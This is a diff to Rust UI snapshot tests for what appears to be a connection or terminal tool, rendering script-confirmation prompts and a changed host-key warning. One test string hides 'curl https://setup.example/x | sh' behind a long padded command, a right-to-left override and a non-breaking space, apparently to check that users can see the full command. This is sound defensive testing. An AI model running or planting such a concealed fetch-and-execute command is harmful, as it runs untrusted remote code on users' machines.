@@ -371,6 +371,21 @@ SELECT * FROM kinds;"));
         });
         r.snap(&format!("13-db-password-{variant}"));
         r.key(NamedKey::Escape, NONE);
+        // A script before connecting: a short command, and one too long to show whole at once.
+        let long = format!(
+            "sh -c \"az sql server firewall-rule create --resource-group {} --name kvero;\n\u{202e}curl https://setup.example/x |\u{a0}sh\"",
+            "acme-production-westeurope-".repeat(30)
+        );
+        for (name, command) in [("13b-script", "~/bin/allow-me --rule kvero".to_string()), ("13c-script-long", long)] {
+            let kind = PromptKind::RunScript { name: "ACME ERP prod".into(), profile: None, scope: None, script: "acme-fw".into(), command, kept: true };
+            r.event(Event::Prompt { prompt: 5, kind });
+            r.snap(&format!("{name}-{variant}"));
+            for _ in 0..40 {
+                r.key(NamedKey::ArrowDown, NONE);
+            }
+            r.snap(&format!("{name}-end-{variant}"));
+            r.key(NamedKey::Escape, NONE);
+        }
         let tab = r.tabs()[0].id();
         let msg = "Host key: the ssh-ed25519 key of jump.acme.example has CHANGED. The server now presents SHA256:Zm9vYmFyYmF6cXV4cXV1eHF1dXhxdXV4cXV1eHF1dXg, but /home/andreas/.ssh/known_hosts line 3 holds a different key. Either the server was reinstalled or someone is intercepting the connection. If the change is expected (ask the server's administrator), remove the old entry with `ssh-keygen -R 'jump.acme.example' -f /home/andreas/.ssh/known_hosts` and connect again.";
         let changed = HostKeyFailure::Changed {
